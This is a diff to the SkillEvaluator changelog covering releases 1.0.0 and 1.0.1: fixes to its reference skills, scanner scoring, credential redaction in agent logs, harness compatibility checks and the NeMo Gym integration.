+  40,000 letters `r` take milliseconds instead of 10 to 13 seconds. Text the
+  lexer cannot split is read in one pass, command by command, where more
+  than 65,536 distinct `rm` fragments get it, and so does a command read for
+  a quoted `rm` name or for `eval`, `env -S` or pager text that may run
+  `rm`, also one inside such text, when it is over 64 KiB or 4,096 tokens.
+  These readings stop once the texts they check count 256 KiB of a trace,
+  each word, shell operator and substitution counting 10 characters more,
+  and the rest of the trace keeps its earlier reading.
+- The text-analyzer reference skill counts a sentence end only when `.`, `!` or
+  `?` is followed by whitespace or the end of the text, so file names, decimals
+  and version numbers stay in one sentence. Closing quotes, Markdown emphasis
+  and citation or footnote markers such as `[1]` or `[^1]` after the terminator
+  still end it. `--file` on a directory or an unreadable path prints `Error:`
+  on stderr and exits 1 instead of a traceback.
+- The bundled api-caller skill resolves OpenAPI 3 operation, path-item and
+  document `servers` URLs (including relative URLs against the final spec URL
+  after redirects), builds Swagger 2.0 base URLs from `schemes`, `host` and
+  `basePath`, substitutes server variable defaults, and reports missing path
+  parameters as an input error instead of requesting a placeholder path.
+- Restore a temporary-cleanup exemption for a narrow, NUL-delimited
+  find-to-xargs pipeline under a literal temporary root: these pipelines now
+  score Security `1.0` instead of a destructive-command finding. Unknown
+  producers, joined shell words and link traversal keep the finding.
+- The calculator reference skill refuses Boolean constants and caps whole-number
+  results at 1000 digits; results that involve a division or a decimal number
+  stay within the floating-point range (about 1.8e308), as before. It checks
+  exponentiation before computing it, so integer results of 1001 to 4300
+  digits, which printed before, now return
+  `Error: result is too large`. Larger, infinite or non-real results report an
+  error instead of hanging or raising a cryptic conversion error. The limits
+  apply to intermediate values as well as the final result, so
+  `10**1000 - 10**1000`, which printed `Result: 0` before, now returns
+  `Error: result is too large` because each power has 1001 digits.
+- The task-list reference skill's `list` operation shows cancelled tasks in a
+  `Cancelled:` group after Completed. They were counted in the progress total
+  but never printed, so a list whose only task was cancelled showed just the
+  `Task List (0/1 completed)` header.
+- The calculator reference skill reports an unsupported unit pair, such as
+  `100 celsius to kelvin`, as `Error: Unknown conversion: celsius to kelvin.`
+  followed by the supported units, as its troubleshooting table describes.
+  These requests previously fell through to arithmetic parsing and printed a
+  Python syntax error.
+- Reject malformed NVIDIA Build backend tool-call names before Anthropic or
+  Responses streams start, so invalid model output cannot poison replayed tool history.
+- Local directory downloads disable macOS-generated AppleDouble tar entries
+  so extended attributes do not create nonexistent source-file errors. Real
+  user-authored `._` files and existing containment checks are preserved.
+- Retained aggregate Harbor jobs include a provenance log identifying their real
+  source jobs, allowing Harbor analysis to discover the merged trials without
+  implying an independent execution.
+- Custom graders on task images whose `python3` is 3.9 no longer fail with a
+  `TypeError` that scored every trial 0.0, including the SkillEvaluator default
+  score in `default_plus_custom` mode; rerun affected evaluations. Boolean,
+  non-finite and out-of-range scores are still rejected.
+- Redact generated NVIDIA Build bridge credentials from retained agent logs,
+  session files, and trajectories. Masking keeps file sizes and recorded usage
+  metrics. Files that cannot be masked (files over 64 MiB, anything past the
+  first 10,000 files and folders in the agent log folder, and entries that
+  cannot be listed, read or replaced) keep their contents. If that happens
+  before Harbor converts the logs, the trial skips the conversion, so it has
+  no `trajectory.json` and no usage counts. With a token or cost budget, such
+  a trial counts as unmeasured usage, so the run stops admitting further
+  attempts. The limits apply to every file in the agent log folder, whether
+  or not it holds the credential, including the skills Harbor copies to
+  `sessions/skills/` for Claude Code, so a skill with a file over 64 MiB makes
+  NVIDIA Build Claude Code trials lose their `trajectory.json` and usage
+  counts. A warning about unmasked files, with the credential masked in the
+  file name it reports, is written to the trial's `trial.log` and the job's
+  `job.log`.
+
+## 1.0.1 - 2026-11-17
+
+### Documentation
+
+- Refresh the versioned CI catalog and comments-only setup for 1.0.1, and
+  clarify that all-tier CLI onboarding was already included in 0.9.0.
+  Keep published PyPI availability separate from the new release pins.
+- Describe Harness Check, JUnit and the NeMo Gym adapter as 1.0.1 capabilities
+  while keeping package availability explicit.
+
+### Fixed
+
+- Disable OpenCode snapshots by default to avoid broken-pipe failures after a
+  completed task, while preserving explicit user snapshot settings.
+- Preserve opaque Claude gateway model IDs across Docker, local, and native Harbor
+  command construction while keeping native Anthropic, Vertex, and Bedrock routes
+  independent from a gateway-backed judge.
+- Count a standalone Tier 2 evaluation as one skill in JSON and HTML reports,
+  and prioritize failed-runtime recovery without hiding authored source or runner
+  instructions.
+- Select starter-demo score expectations by the installed evaluator version,
+  preserving the released 0.9.0 example while recognizing the 1.0.0 scores.
+- Retain the GitLab tools revision in aggregated report provenance.
+- Document the tested editable NeMo Gym installation required by OpenCode and
+  the completed Codex, Claude Code, and OpenCode live paired runs.
+
+- Folder validators apply skill-discovery exclusions only below the requested
+  scan root. A checkout inside a directory named `results`, `evals`, or `.versions`
+  no longer loses every live skill, while nested evaluation snapshots remain excluded.
+
+- Reject duplicate price-file keys and boolean rates before budget accounting, and report unrepresentable integer rates as configuration errors.
+- The bundled `create-custom-grader` example now ships the benchmark folder and
+  existing skill its first two cases ask the agent to convert, under
+  `evals/files/`, and each case declares `files` so only its own fixture is
+  staged. Previously those cases had no workspace input to work from.
+- The bundled `api-caller` example no longer fails Tier 2 deduplication: its
+  two scripts share one HTTP(S) URL check from `scripts/url_safety.py` instead
+  of each defining `_validate_http_url()`, and `call_api.py` no longer repeats the
+  SKILL.md usage section in its module docstring.
+- Tier 3 dataset generation no longer names an import-only helper module, such
+  as `url_safety.py`, as a case's `expected_script` when the skill has a script
+  that does something when run. A skill with one script, or only helpers, keeps
+  its previous choice.
+
+## 1.0.0 - 2026-11-17
+
+### Release overview
+
+SkillEvaluator 1.0.0 adds harness compatibility checks, CI report integrations,
+and improvements to evaluation reliability, security, and reporting. The merged
+source-preparation snapshot is `d8e4e82878a95c44a1881c9e200fb8e568c63923`.
+Compared with published v0.9.0, it contains 210 change PRs plus release-preparation
+PR [#600](https://github.com/NVIDIA/SkillEvaluator/pull/600), or 211 PRs in total.
+PR #498 is already included in v0.9.0 and is excluded from that count.
+Main subsequently incorporated [#611](https://github.com/NVIDIA/SkillEvaluator/pull/611)
+at `0f3d980d1feb322da768c92d1735973f39be3d0d`. The draft scope through that
+revision is 211 change PRs plus #600, or 212 PRs total; final source identities
+must be updated when the release is frozen.
+
+### Highlights
+
+- Make Tier 1 Efficiency, Discoverability, and Correctness rules configurable
+  through `--quality-config`: token-budget, description-length, and reserved-name
+  settings, deductions, messages, and suggestions. Packaged scores stay the same;
+  affected finding IDs and the packaged quality-config digest change once (#611).
+- Add `skillevaluator harness-check` and a Tier 1 compatibility panel for Claude
+  Code, Codex, Copilot CLI, Hermes, OpenClaw, and OpenCode. Versioned static
+  profiles cover discovery, frontmatter, description and delivery limits,
+  invocation fields, duplicate installations, and plugin components. Findings
+  are advisory under the default policy; standalone `harness-check` exits 0.
+- Add JUnit XML reports with `-r junit`. Incomplete checks are errors, checks
+  that did not run are skipped, and failures follow the same gate as exit codes.
+- Add offline pre-commit hooks: `skillevaluator-quality`,
+  `skillevaluator-schema`, and `skillevaluator-lint-scripts`. These hooks need
+  no API key, Docker, network access, or scanner downloads.
+- 🎯 **NeMo Gym integration:** run Tier 3 evaluations through NeMo Gym with
+  SkillEvaluator’s grading and reports. [Get started](https://docs.nvidia.com/skills/skillevaluator/nemo-gym).
+  The integration is experimental; Harbor remains the default backend.
+- Add opt-in grader qualification coverage policies, risk limits, preflight
+  checks, and retained assessment evidence. These tools and the synthetic pilot
+  do not establish grader reliability or release qualification.
+- Add a reusable workflow for scored Tier 1 PR comments without hosted reports
+  or GitHub Pages. Existing generated CI configurations retain their pins.
+- Improve partial-run evidence, budget-denied and skipped-baseline reporting,
+  token and cost accounting, price provenance, and benchmark verdicts.
+- Expand credential redaction, improve activation and declarative-check evidence,
+  enforce scanner pins, and preserve incomplete scans as incomplete.
+- Refresh HTML reports, improve SARIF path encoding, and add dataset-first
+  onboarding, installation guidance, and a metrics reference.
+
+### Additional fixes included at merge
+
+- [#738](https://github.com/NVIDIA/SkillEvaluator/pull/738): exclude punctuation-only
+  tokens from the text-analyzer's top words.
+- [#737](https://github.com/NVIDIA/SkillEvaluator/pull/737): accept signed calculator
+  conversions and reject trailing or malformed input.
+- [#760](https://github.com/NVIDIA/SkillEvaluator/pull/760): avoid Python lint
+  recursion failures on valid expressions.
+
+All three fixes are included in the merged source snapshot, although they were
+absent from #600's original preparation branch. No main-branch change was missing
+at that merge snapshot.
+
+### Upgrade and compatibility notes
+
+- Python 3.12-3.14 remains supported. Base installation now includes Bandit and
+  uv; Tier 2/3 still require their extras. Managed scanners download on first use.
+- Default author-attribution requirements become advisory. Use `--profile
+  registry` for strict author and metadata-ID requirements. Policy digests change.
+- Rename severity overrides from `SECURITY.Unknown (AE1)` to
+  `SECURITY.Incomplete referenced artifact analysis (AE1)`. AE1 finding IDs
+  change once with the improved finding text.
+- Unverified hook payloads now trigger a Critical security gate failure that
+  severity overrides and `--llm-verify` cannot clear.
+- Managed SkillSpector moves to 2.13.4. NVIDIA Build defaults to
+  `nvidia/nemotron-3.5-lightning-30b-a3b`; SkillSpector's Anthropic/Bedrock defaults
+  move to Claude Opus 5.5. Explicit model overrides remain available.
+- NeMo Gym is experimental and Docker-only. It requires the separately pinned
+  compatible runtime; public `nemo-gym==0.7.0` is incompatible. Specific Codex and
+  Claude Code live runs are recorded; OpenCode currently fails during Gym agent
+  setup. Broader agent/grading combinations still need qualification.
+- Existing CI workflows keep immutable pins and require an explicit update.
+  The 1.0.0 source preparation does not replace final CI image/bundle and package
+  verification, or complete product publication.
+
+The [full PR inventory](https://github.com/NVIDIA/SkillEvaluator/pull/600) and
+[detailed source changelog](https://github.com/NVIDIA/SkillEvaluator/blob/d8e4e82878a95c44a1881c9e200fb8e568c63923/CHANGELOG.md)
+record the release scope. Final published artifacts must identify their own
+reviewed source revision.
+
+### Added
+
 - Dataset-first Tier 3 walkthrough: prepare and review cases before an explicit
   live evaluation, with a short dataset guide and concise run-settings page.
   Tier 1 and Tier 2 now have short first-run paths; detailed checks, policies,
@@ -121,8 +1470,9 @@ All notable changes to SkillEvaluator are documented in this file.
 - New advisory Tier 1 `harness` check: for each agent harness (`claude-code`,
   `codex`, `copilot-cli`, `hermes`, `openclaw`, `opencode`) it reports whether the
   skill `loads`, is `degraded` or is `not_loaded`, from versioned profiles shipped
-  with the package. It runs by default, never fails the run, lists its findings in
-  every report and adds a `harness_compatibility` block to JSON. `--harness
+  with the package. It runs by default and is advisory under the default policy;
+  custom policies may promote findings. It lists its findings in every report
+  and adds a `harness_compatibility` block to JSON. `--harness
   codex,claude-code` narrows the harnesses and `--harness-profiles DIR` loads
   profiles from a directory. The first rules flag a skill installed outside the
   folders a harness scans.
@@ -139,8 +1489,11 @@ All notable changes to SkillEvaluator are documented in this file.
   `TARGET` help interface but still needs independent native runtime qualification.
   CLI compatibility is checked before dataset generation or task staging, with bounded combined help output and process-group cleanup on timeout,
   interruption or overflow. Doctor no longer treats an installed version as runtime readiness.
-  Live Codex, Claude Code and OpenCode support remains unverified. The adapter's
-  intended contract runs the Tier 3 cases on NeMo Gym instead
+  Specific Codex and Claude Code live runs are recorded on the pinned runtime.
+  OpenCode currently fails during Gym agent setup before either arm starts.
+  Broader agent/grading combinations, custom-Dockerfile runs and input-file
+  handling still need independent qualification. The adapter's intended
+  contract runs the Tier 3 cases on NeMo Gym instead
   of Harbor (`--backend harbor`, the default, is unchanged). The same
   `evals.json` cases are generated as task folders, and NeMo Gym's own
   orchestrator, agent harness (Codex, Claude Code, OpenCode) and Docker sandbox
@@ -159,6 +1512,21 @@ All notable changes to SkillEvaluator are documented in this file.
   cannot be confirmed stopped after a timeout or interruption, no further arm starts
   beside it and the failure is reported. After a timeout, the failed run still keeps
   the scores of the arms that finished.
+- Add four configurable quality rules to the `--quality-config` file. Each
+  sets `points`, `message` and `suggestion` plus one setting, and `points: 0`
+  turns it off:
+
+  | Rule | Setting | Packaged value |
+  | --- | --- | --- |
+  | `efficiency.token_budget` | `max_tokens` | 5,000 |
+  | `discoverability.description_too_short` | `min_chars` | 20 |
+  | `discoverability.description_too_long` | `max_chars` | 200 |
+  | `correctness.reserved_name` | `terms` | `anthropic`, `claude` |
+
+  Please note - This change set moves hard coded values into the default
+  quality config file, so scores, deductions and severities are unchanged,
+  but the before/after `finding_id` will be different. A custom file from
+  an earlier version keeps its digest; the packaged digest changes once.
 
 - Tier 1 **Incomplete referenced artifact analysis (AE1)** findings from
   SkillSpector now say why SkillSpector stopped inspecting the file that a skill
@@ -477,12 +1845,27 @@ All notable changes to SkillEvaluator are documented in this file.
 
 ### Fixed
 
+- Script lint measures control-flow nesting without recursively walking expression
+  nodes, so valid long operator or attribute chains no longer abort advisory
+  checks for that script and subsequent files.
+
 - GitLab JUnit collection includes nested skill folders in catalog reports.
+- Tier 3 OpenCode with-skill trials no longer exit 1 with `EPIPE: broken pipe, write` after a
+  finished answer (#757). OpenCode's snapshot passed the workspace file list to
+  `git check-ignore --stdin` for a `/workspace/.git` that does not exist, and git could exit before
+  reading it. The baseline's empty workspace skipped that call. OpenCode trials now run with
+  `"snapshot": false`; a job's `opencode_config` can turn it back on.
 - API caller now percent-encodes scalar OpenAPI path values as individual segments and rejects `.` and `..` values with a JSON input error.
+- The calculator reference skill converts negative values (`-40 celsius to fahrenheit`) and takes negative
+  percentages, and no longer answers `10% of 50 + 5` with `Result: 5` by ignoring the rest of the input.
+  Such input, and a malformed number like `1.2.3 km to miles`, now gets the usual `Error:` line instead
+  of a wrong result or a traceback.
 - Direct Tier 1 validates the target, selected checks and LLM configuration before
   preparing scanners, so configuration errors do not trigger downloads or stdout noise.
 - Documentation-only CI follows imports through collected test modules and
   package initializers, so dependent documentation assertions are included.
+- The text-analyzer reference skill no longer lists punctuation-only tokens as top words. An ellipsis
+  (`...`) was counted as the empty word `""` and a dash (`-`) as a word, pushing real words out of the top 5.
 - The Tier 1 PII scan no longer stalls on a long identifier before an IPv4-shaped value. A line with a
   30-letter name followed by `= "8.8.0.8"` took about a minute to scan, and every further letter doubled that.
 - On Windows, stopping a Tier 3 Harbor run no longer fails with `Harbor process-tree cleanup could not be
@@ -498,6 +1881,7 @@ All notable changes to SkillEvaluator are documented in this file.
 
 - Partially executed evaluation arms retain scored attempts and per-arm scores without treating missing attempts as failures or enabling aggregate comparisons.
 - Script lint now runs advisory AST checks on Python files with one leading UTF-8 BOM.
+- Task-list descriptions containing status words retain their text and pending status after reload.
 - Failed Tier 3 arms retain scored and errored trial activation diagnostics without restoring aggregate quality or lift, or double-counting token usage.
 - Budget-limited Tier 3 coverage checks retain admitted attempt ordinals, avoiding false missing/excess errors when a denied slot leaves a gap.
 - HTML reports retain budget context for fully budget-denied runs without
